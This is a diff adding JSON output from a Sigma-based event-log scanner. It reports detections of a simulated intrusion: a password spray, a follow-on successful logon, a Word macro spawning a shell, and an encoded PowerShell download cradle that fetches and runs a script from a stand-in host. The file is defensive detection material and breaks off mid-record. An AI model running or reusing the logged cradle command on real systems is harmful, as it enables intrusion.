@@ -1,0 +1,1958 @@
+{
+  "tool": "sigma-evtx",
+  "version": "1.0.0",
+  "summary": {
+    "events": 34,
+    "events_in_scope": 34,
+    "computers": [
+      "DC01.corp.example",
+      "FS01.corp.example",
+      "WS01.corp.example"
+    ],
+    "first_event": "2026-03-14T08:58:00.000000Z",
+    "last_event": "2026-03-14T09:31:00.000000Z",
+    "channels": {
+      "Security": 19,
+      "Microsoft-Windows-Sysmon/Operational": 12,
+      "Microsoft-Windows-PowerShell/Operational": 2,
+      "System": 1
+    },
+    "rules": {
+      "detection": 22,
+      "correlation": 5,
+      "filter": 1,
+      "skipped_by_status": 0
+    },
+    "hits": 19,
+    "hits_by_level": {
+      "critical": 3,
+      "high": 12,
+      "medium": 4,
+      "low": 0,
+      "informational": 0
+    },
+    "rules_matched": 19,
+    "rule_errors": {}
+  },
+  "hits": [
+    {
+      "level": "high",
+      "kind": "correlation",
+      "first_seen": "2026-03-14T08:58:00.000000Z",
+      "last_seen": "2026-03-14T08:58:48.000000Z",
+      "rule": {
+        "id": "e8e81251-083e-4493-99be-490f0f8cc866",
+        "name": "password_spray",
+        "title": "Password Spray From One Source",
+        "status": "test",
+        "level": "high",
+        "description": "Failed logons for at least 5 different accounts from one source address within 10 minutes.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1110.003"
+        ],
+        "attack": [
+          "T1110.003"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/correlations/corr_password_spray.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 9,
+      "fields": {
+        "IpAddress": "198.51.100.66"
+      },
+      "correlation_type": "value_count",
+      "summary": "9 distinct TargetUserName in 9 events within 48s (window 10m)",
+      "events": [
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 1,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "bob",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:06.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 2,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "carol",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:12.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 3,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "dave",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:18.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 4,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "erin",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:24.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 5,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "frank",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:30.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 6,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "grace",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:36.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 7,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "heidi",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:42.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 8,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "ivan",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:48.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 9,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "judy",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    },
+    {
+      "level": "critical",
+      "kind": "correlation",
+      "first_seen": "2026-03-14T08:58:48.000000Z",
+      "last_seen": "2026-03-14T09:02:10.000000Z",
+      "rule": {
+        "id": "a722a18d-2b4e-46b8-a326-490ad1c83788",
+        "name": null,
+        "title": "Password Spray Followed by a Successful Logon",
+        "status": "test",
+        "level": "critical",
+        "description": "A password spray from an address, followed within 30 minutes by a successful network\nlogon from the same address. This chains two correlations: the spray rule is itself\na value_count correlation.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1110.003",
+          "attack.initial_access",
+          "attack.t1078"
+        ],
+        "attack": [
+          "T1110.003",
+          "T1078"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/correlations/corr_spray_then_success.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 10,
+      "fields": {
+        "IpAddress": "198.51.100.66"
+      },
+      "correlation_type": "temporal_ordered",
+      "summary": "password_spray -> network_logon within 3m (window 30m)",
+      "events": [
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 1,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "bob",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:06.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 2,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "carol",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:12.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 3,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "dave",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:18.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 4,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "erin",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:24.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 5,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "frank",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:30.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 6,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "grace",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:36.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 7,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "heidi",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:42.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 8,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "ivan",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4625,
+          "TimeCreated": "2026-03-14T08:58:48.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 9,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "judy",
+            "TargetDomainName": "CORP",
+            "Status": "0xc000006d",
+            "FailureReason": "%%2313",
+            "SubStatus": "0xc000006a",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "TransmittedServices": "-",
+            "LmPackageName": "-",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "51234"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4624,
+          "TimeCreated": "2026-03-14T09:02:10.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 10,
+          "EventData": {
+            "SubjectUserSid": "S-1-0-0",
+            "SubjectUserName": "-",
+            "SubjectDomainName": "-",
+            "SubjectLogonId": "0x0",
+            "TargetUserSid": "S-1-5-21-3623811015-3361044348-30300820-1104",
+            "TargetUserName": "alice",
+            "TargetDomainName": "CORP",
+            "TargetLogonId": "0x408dc7",
+            "LogonType": "3",
+            "LogonProcessName": "NtLmSsp ",
+            "AuthenticationPackageName": "NTLM",
+            "WorkstationName": "KALI",
+            "LogonGuid": "{00000000-0000-0000-0000-000000000000}",
+            "TransmittedServices": "-",
+            "LmPackageName": "NTLM V2",
+            "KeyLength": "0",
+            "ProcessId": "0x0",
+            "ProcessName": "-",
+            "IpAddress": "198.51.100.66",
+            "IpPort": "49712",
+            "ImpersonationLevel": "%%1833",
+            "ElevatedToken": "%%1843"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:02.000000Z",
+      "last_seen": "2026-03-14T09:05:02.000000Z",
+      "rule": {
+        "id": "af151173-8871-4445-91b1-1a1d56e1ab90",
+        "name": null,
+        "title": "Office Application Spawns a Shell",
+        "status": "test",
+        "level": "high",
+        "description": "A Microsoft Office process started cmd.exe, PowerShell, a script host or mshta. Macro and\nOLE-based droppers do this; Office itself almost never needs to.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.initial_access",
+          "attack.t1566.001",
+          "attack.execution",
+          "attack.t1204.002"
+        ],
+        "attack": [
+          "T1566.001",
+          "T1204.002"
+        ],
+        "references": [
+          "https://attack.mitre.org/techniques/T1566/001/"
+        ],
+        "falsepositives": [
+          "Add-ins that shell out (rare; review the command line)"
+        ],
+        "path": "rules/windows/process_creation/proc_creation_office_spawns_shell.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "cmd.exe /c powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+        "User": "CORP\\alice"
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:05:02.000000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 2,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:05:02.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001028}",
+            "ProcessId": "4136",
+            "Image": "C:\\Windows\\System32\\cmd.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "cmd.exe",
+            "CommandLine": "cmd.exe /c powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=AAD80E22AAD80E22AAD80E22AAD80E22AAD80E22AAD80E22AAD80E22AAD80E22",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001027}",
+            "ParentProcessId": "4135",
+            "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\alice\\Downloads\\Invoice_4471.docm\"",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:02.300000Z",
+      "last_seen": "2026-03-14T09:05:02.300000Z",
+      "rule": {
+        "id": "92fae04d-efeb-432e-8601-54984b5845ef",
+        "name": null,
+        "title": "Encoded PowerShell Command Contains a Download Cradle",
+        "status": "test",
+        "level": "high",
+        "description": "Looks inside the base64 payload of powershell -EncodedCommand without decoding it.\nPowerShell encodes the script as UTF-16LE before base64, so the rule applies the\nwide and base64offset modifiers to each keyword, which matches it at any of the\nthree possible byte alignments.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.execution",
+          "attack.t1059.001",
+          "attack.command_and_control",
+          "attack.t1105"
+        ],
+        "attack": [
+          "T1059.001",
+          "T1105"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/process_creation/proc_creation_powershell_encoded_iex.yml"
+      },
+      "computers": [
+        "WS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "CommandLine": "powershell  -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:05:02.300000Z",
+          "Computer": "WS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 3,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:05:02.300",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000106C}",
+            "ProcessId": "4204",
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "PowerShell.EXE",
+            "CommandLine": "powershell  -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+            "CurrentDirectory": "C:\\Users\\alice\\",
+            "User": "CORP\\alice",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "Medium",
+            "Hashes": "SHA256=FE00059FFE00059FFE00059FFE00059FFE00059FFE00059FFE00059FFE00059F",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-00000000106B}",
+            "ParentProcessId": "4203",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "ParentCommandLine": "cmd.exe /c powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADYANgAvAGEALgBwAHMAMQAnACkA",
+            "ParentUser": "CORP\\alice"
+          },
+          "source": "samples/attack/WS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "medium",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:05:02.300000Z",
